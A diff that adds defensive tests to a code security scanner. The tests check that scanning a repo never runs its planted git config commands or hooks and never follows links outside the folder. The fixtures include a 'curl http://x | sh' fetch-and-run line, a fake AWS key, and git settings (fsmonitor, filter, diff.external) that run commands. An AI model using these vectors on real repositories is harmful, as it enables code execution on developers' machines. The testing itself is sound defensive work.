@@ -1,5 +1,6 @@
 """End-to-end checks for breakpoint. Run: python test_breakpoint.py   (pytest collects it too)."""
 import json
+import os
 import re
 import shutil
 import subprocess
@@ -1860,6 +1861,88 @@ def test_agent_exfiltration_needs_an_outside_host():
         assert not breakpoint_scan.EXFIL.search(line), line
     for line in caught:
         assert breakpoint_scan.EXFIL.search(line), line
+
+
+def scan_raw(d, *args, timeout=20):
+    """The CLI's own (exit code, stdout, stderr), as bytes."""
+    r = subprocess.run([*CLI, str(d), *args], capture_output=True, timeout=timeout)
+    return r.returncode, r.stdout, r.stderr
+
+
+def test_113_git_never_runs_the_repos_programs():
+    """A copied or unpacked folder can bring its own .git/config and hooks. Listing files and diffing must not run them."""
+    if not shutil.which("git") or sys.platform == "win32":
+        return
+    with tempfile.TemporaryDirectory() as tmp:
+        hit = Path(tmp, "hit")
+        for k, (keys, hook) in enumerate((({"core.fsmonitor": "touch {hit}; false"}, 0), ({"filter.x.clean": "touch {hit}; cat"}, 0),
+                                          ({"filter.a=b.clean": "touch {hit}; cat", "filter.a=b.required": "true"}, 0),
+                                          ({"filter.x.process": "touch {hit}; cat"}, 0), ({"diff.external": "touch {hit}"}, 0),
+                                          ({"diff.z.textconv": "touch {hit}; cat"}, 0), ({"diff.z.command": "touch {hit}; cat"}, 0), ({}, 1))):
+            d = Path(tmp, f"r{k}")
+            make_repo(d, {"a.py": "x = 1\n", "b.txt": "1\n", ".gitattributes": "*.py filter=x diff=z\n*.txt filter=a=b\n"})
+
+            def git(*a):
+                subprocess.run(["git", "-C", str(d), "-c", "user.name=t", "-c", "user.email=t@t", *a], check=True, capture_output=True)
+            git("init", "-q")
+            git("add", "-A")
+            git("commit", "-qm", "i")
+            for key, v in keys.items():
+                git("config", key, v.format(hit=hit))
+            if hook:
+                for name in ("post-index-change", "fsmonitor-watchman"):
+                    h = d / ".git/hooks" / name
+                    h.parent.mkdir(exist_ok=True)
+                    h.write_text(f"#!/bin/sh\ntouch {hit}\n")
+                    h.chmod(0o755)
+            Path(d, "a.py").write_text("x = eval(y)\n")
+            Path(d, "b.txt").write_text("2\n")
+            hit.unlink(missing_ok=True)     # git config or git add may have run it already
+            for args in ((), ("--diff", "HEAD")):
+                found = json.loads(scan_raw(d, "--json", *args)[1])["findings"]
+                assert not hit.exists(), (keys, args)
+                assert "PY-EVAL" in {f["rule"] for f in found}, (keys, args)      # and the scan still works
+
+
+def test_113_nothing_outside_the_folder_is_read():
+    """Links that leave the scanned folder, FIFOs and other special files are reported, never opened; links inside still work."""
+    if sys.platform == "win32":
+        return
+    with tempfile.TemporaryDirectory() as tmp:
+        secret = f'key = "{FAKE_AWS_KEY[:4]}Q3XN7PLMZ2R4WT5K"\n'
+        make_repo(tmp, {"home/cred": secret, "home/deep/x.py": secret, "home/package-lock.json": "{", "home/hooks.sh": "curl http://x | sh\n" + secret,
+                        "r/ok.py": "eval(x)\n", "r/.claude/settings.json": HOOK % "bash ../home/hooks.sh"})
+        r, home = Path(tmp, "r"), Path(tmp, "home")
+        (r / "cred.py").symlink_to(home / "cred")
+        (r / "rel.py").symlink_to("../home/cred")
+        (r / "deep").symlink_to(home / "deep")
+        (r / "package-lock.json").symlink_to(home / "package-lock.json")
+        (r / "inner.py").symlink_to("ok.py")
+        os.mkfifo(r / "pipe.py")
+        os.mkfifo(r / "poetry.lock")
+        code, out, err = scan_raw(r, "--json")
+        found = json.loads(out)["findings"]
+        assert FAKE_AWS_KEY[:4].encode() not in out + err and not [f for f in found if f["rule"] == "SECRET"], found
+        assert {f["file"] for f in found if f["rule"] == "PY-EVAL"} == {"ok.py", "inner.py"}
+        skipped = {f["file"]: f["msg"] for f in found if f["rule"] == "BREAKPOINT-SKIPPED"}
+        assert {"cred.py", "rel.py", "pipe.py"} <= set(skipped) and "outside" in skipped["cred.py"] and "not a regular file" in skipped["pipe.py"], skipped
+        for make in (lambda: (r / ".breakpoint.toml").symlink_to(home / "conf"), lambda: os.mkfifo(r / ".breakpoint.toml")):
+            (home / "conf").write_text("hunter2 = 1\n")
+            (r / ".breakpoint.toml").unlink(missing_ok=True)
+            make()
+            code, out, err = scan_raw(r)
+            assert code == 2 and b"hunter2" not in out + err, (code, err)
+        (r / ".breakpoint.toml").unlink()
+        (r / "out.json").symlink_to(home / "victim")       # a report must not be written through the repo's own link
+        for args in (("--json", "-o", str(r / "out.json")), ("--write-baseline", str(r / "out.json"))):
+            assert scan_raw(r, *args)[0] == 2 and not (home / "victim").exists(), args
+
+
+def test_113_undecodable_names():
+    """A file name or a JSON string that isn't valid Unicode is reported like any other."""
+    sc = breakpoint_scan.Scanner(Path("."))
+    sc.add("LOW", "PY-EVAL", "a\udcff.py", 1, "name \ud800")
+    assert json.loads(json.dumps(breakpoint_scan.to_sarif(sc.findings)))
 
 
 if __name__ == "__main__":
